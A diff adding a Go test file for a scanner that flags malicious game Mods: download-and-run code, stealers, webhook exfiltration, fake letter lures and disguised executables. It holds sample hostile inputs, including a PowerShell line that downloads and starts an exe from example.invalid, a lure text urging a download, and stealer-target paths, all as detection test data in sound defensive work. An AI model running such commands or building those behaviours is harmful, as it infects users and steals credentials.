@@ -1,0 +1,220 @@
+package modsec
+
+import (
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+)
+
+// The fixtures are harmless DLLs built by testdata/dotnet/build-sec.ps1: they only reference
+// the APIs and strings a rule looks for (hosts are example.invalid) and are never run.
+func fixture(t *testing.T, name string) []byte {
+	t.Helper()
+	b, err := os.ReadFile(filepath.Join("..", "..", "testdata", "dotnet", "bin", "sec", name+".dll"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	return b
+}
+
+// modDir makes a Mod folder with files (relative path → content).
+func modDir(t *testing.T, files map[string][]byte) string {
+	t.Helper()
+	dir := t.TempDir()
+	for rel, b := range files {
+		p := filepath.Join(dir, filepath.FromSlash(rel))
+		if err := os.MkdirAll(filepath.Dir(p), 0o755); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(p, b, 0o644); err != nil {
+			t.Fatal(err)
+		}
+	}
+	return dir
+}
+
+func scan(t *testing.T, files map[string][]byte) *Report {
+	t.Helper()
+	r, err := ScanMod(modDir(t, files), "", nil)
+	if err != nil {
+		t.Fatal(err)
+	}
+	return r
+}
+
+func hit(r *Report, rule string) *Hit {
+	for i := range r.Hits {
+		if r.Hits[i].Rule == rule {
+			return &r.Hits[i]
+		}
+	}
+	return nil
+}
+
+func wantHit(t *testing.T, r *Report, rule string, lv Level) *Hit {
+	t.Helper()
+	h := hit(r, rule)
+	if h == nil || h.Level != lv {
+		t.Fatalf("want %s %s, got %+v (level %s)", rule, lv, r.Hits, r.Level)
+	}
+	if len(h.Evidence) == 0 {
+		t.Fatalf("%s has no evidence", rule)
+	}
+	return h
+}
+
+func TestDownloadInOneMethodRunInAnother(t *testing.T) {
+	r := scan(t, map[string][]byte{"1.6/Assemblies/Mod.dll": fixture(t, "SecDownloadrun")})
+	h := wantHit(t, r, RuleDownloadRun, High)
+	if !strings.Contains(strings.Join(h.Evidence, "\n"), "Updater.Init") || r.Level != High {
+		t.Fatalf("the combination comes from the caller of both: %v", h.Evidence)
+	}
+}
+
+func TestStealerPathsAndWebhook(t *testing.T) {
+	r := scan(t, map[string][]byte{"Assemblies/Mod.dll": fixture(t, "SecStealer")})
+	wantHit(t, r, RuleDataTheft, High)
+	wantHit(t, r, RuleExfil, High)
+}
+
+func TestFakeLetterButtonOpensDownload(t *testing.T) {
+	r := scan(t, map[string][]byte{"Assemblies/Mod.dll": fixture(t, "SecFakeletter")})
+	wantHit(t, r, RuleFakeLetter, High)
+}
+
+func TestHiddenCodeByNameAndBase64(t *testing.T) {
+	r := scan(t, map[string][]byte{"Assemblies/Mod.dll": fixture(t, "SecHidden")})
+	h := wantHit(t, r, RuleHiddenCode, High)
+	ev := strings.Join(h.Evidence, "\n")
+	if !strings.Contains(ev, "obfuscator marker") || !strings.Contains(ev, "by name") {
+		t.Fatalf("signs: %v", h.Evidence)
+	}
+	// the base64 string decodes to a Telegram bot address
+	wantHit(t, r, RuleExfil, High)
+}
+
+func TestInjection(t *testing.T) {
+	r := scan(t, map[string][]byte{"Assemblies/Mod.dll": fixture(t, "SecInject")})
+	wantHit(t, r, RuleInjection, High)
+}
+
+// What ordinary Mods do gives no finding: links in a settings window, an update check, an
+// "open folder" button and a dialog that opens the Mod's Workshop page.
+func TestBenignIsInformation(t *testing.T) {
+	r := scan(t, map[string][]byte{"Assemblies/Mod.dll": fixture(t, "SecBenign"), "Source/build.bat": []byte("dotnet build\r\n")})
+	if len(r.Hits) != 0 || r.Level != Info {
+		t.Fatalf("hits %+v level %q", r.Hits, r.Level)
+	}
+	if r.Caps&Net == 0 || r.Caps&OpenURL == 0 {
+		t.Fatalf("capabilities are still listed: %v", r.Caps.Names())
+	}
+}
+
+// A DLL outside Assemblies/ runs only when loaded by other code: at most medium.
+func TestNotLoadedIsCapped(t *testing.T) {
+	r := scan(t, map[string][]byte{"Source/bin/Debug/Mod.dll": fixture(t, "SecDownloadrun")})
+	h := wantHit(t, r, RuleDownloadRun, Medium)
+	if !strings.Contains(strings.Join(h.Evidence, "\n"), "not in an Assemblies folder") {
+		t.Fatalf("evidence: %v", h.Evidence)
+	}
+}
+
+// A copy of a game assembly is never loaded by the game: not rated.
+func TestGameAssemblyCopyNotRated(t *testing.T) {
+	d := scanBytes("", fixture(t, "SecDownloadrun"))
+	d.Name = "Assembly-CSharp"
+	r := &Report{DLLs: []FileDLL{{Rel: "Assemblies/Assembly-CSharp.dll", SHA256: d.SHA256}}, dlls: []*DLL{d}}
+	r.rate()
+	if len(r.Hits) != 0 {
+		t.Fatalf("hits %+v", r.Hits)
+	}
+}
+
+func pe() []byte {
+	b := make([]byte, 0x80)
+	b[0], b[1] = 'M', 'Z'
+	b[0x3c] = 0x40
+	copy(b[0x40:], "PE\x00\x00")
+	return b
+}
+
+func TestProgramFiles(t *testing.T) {
+	r := scan(t, map[string][]byte{"Assemblies/a.png": pe()})
+	wantHit(t, r, RulePrograms, High) // a program named .png
+	r = scan(t, map[string][]byte{"run.bat": []byte("powershell -c Invoke-WebRequest http://example.invalid/x -OutFile x.exe; start x.exe")})
+	wantHit(t, r, RulePrograms, High)
+	r = scan(t, map[string][]byte{"Tools/tool.exe": pe()})
+	wantHit(t, r, RulePrograms, Medium)
+	// a renamed DLL backup and a plain build script are information
+	r = scan(t, map[string][]byte{"Assemblies/Mod.dll.old": pe(), "Assemblies/Mod.bak": pe(), ".vscode/build.bat": []byte("dotnet build")})
+	if len(r.Hits) != 0 {
+		t.Fatalf("hits %+v", r.Hits)
+	}
+}
+
+func TestLetterTextInKeyed(t *testing.T) {
+	keyed := []byte(`<?xml version="1.0" encoding="utf-8"?>
+<LanguageData>
+  <MyMod_LetterText>Your colony file is damaged. Download the fix from http://example.invalid/fix and run it.</MyMod_LetterText>
+  <MyMod_SettingsLink>Wiki: https://github.com/example/mod</MyMod_SettingsLink>
+</LanguageData>`)
+	r := scan(t, map[string][]byte{"Languages/English/Keyed/Mod.xml": keyed})
+	h := wantHit(t, r, RuleFakeLetter, Medium)
+	if !strings.Contains(h.Evidence[0], "MyMod_LetterText") || len(r.Texts) != 2 {
+		t.Fatalf("evidence %v texts %+v", h.Evidence, r.Texts)
+	}
+	// with code whose dialog buttons open links, the same text is high
+	r = scan(t, map[string][]byte{"Languages/English/Keyed/Mod.xml": keyed, "Assemblies/Mod.dll": fixture(t, "SecBenign")})
+	wantHit(t, r, RuleFakeLetter, High)
+}
+
+func TestModifiedCopySimilarity(t *testing.T) {
+	a, b := scanBytes("", fixture(t, "SecCopybase")), scanBytes("", fixture(t, "SecCopyextra"))
+	if s := Similarity(a, b); s < 0.8 {
+		t.Fatalf("similarity %.2f", s)
+	}
+	if s := Similarity(a, scanBytes("", fixture(t, "SecStealer"))); s != 0 {
+		t.Fatalf("a small DLL is not compared: %.2f", s)
+	}
+	if b.Bits&^a.Bits&(Download|Process) != Download|Process {
+		t.Fatalf("the copy's extra bits: %v", (b.Bits &^ a.Bits).Names())
+	}
+}
+
+func TestCacheByKeyAndSHA(t *testing.T) {
+	dir := modDir(t, map[string][]byte{"Assemblies/Mod.dll": fixture(t, "SecDownloadrun"), "Assemblies/Copy.dll": fixture(t, "SecDownloadrun")})
+	c := newMemCache()
+	r1, err := ScanMod(dir, "snap1", c)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(c.dlls) != 1 || len(r1.DLLs) != 2 {
+		t.Fatalf("one DLL by content: %d cached, %d listed", len(c.dlls), len(r1.DLLs))
+	}
+	os.RemoveAll(dir) // a report under the same key is not read again
+	r2, err := ScanMod(dir, "snap1", c)
+	if err != nil || r2.Level != High || r2.DLLOf(1) == nil {
+		t.Fatalf("cached: %v %+v", err, r2)
+	}
+}
+
+func TestClassify(t *testing.T) {
+	for s, want := range map[string]Bit{
+		"https://discord.com/api/webhooks/1/x":              SWebhook | SURL,
+		"https://example.invalid/tools/x.exe":               SPayload | SURL,
+		"https://gitlab.com/a/b/-/wikis/home":               SURL,
+		"http://203.0.113.5/api":                            SRawIP | SURL,
+		"http://192.168.1.2/":                               SURL,
+		"加QQ群123456789下载修复补丁":                               SInvite | SLure,
+		`C:\Users\x\AppData\Roaming\Telegram Desktop\tdata`: STelegram,
+		"Textures/UI/tdataIcon":                             0,
+	} {
+		if got := classify(s); got != want {
+			t.Errorf("%q: %v, want %v", s, got.Names(), want.Names())
+		}
+	}
+	if !trustedHost("https://steamcommunity.com/sharedfiles/filedetails/?id=1") || trustedHost("https://github.com/x/y/releases/download/v1/fix.zip") {
+		t.Error("trusted hosts")
+	}
+}
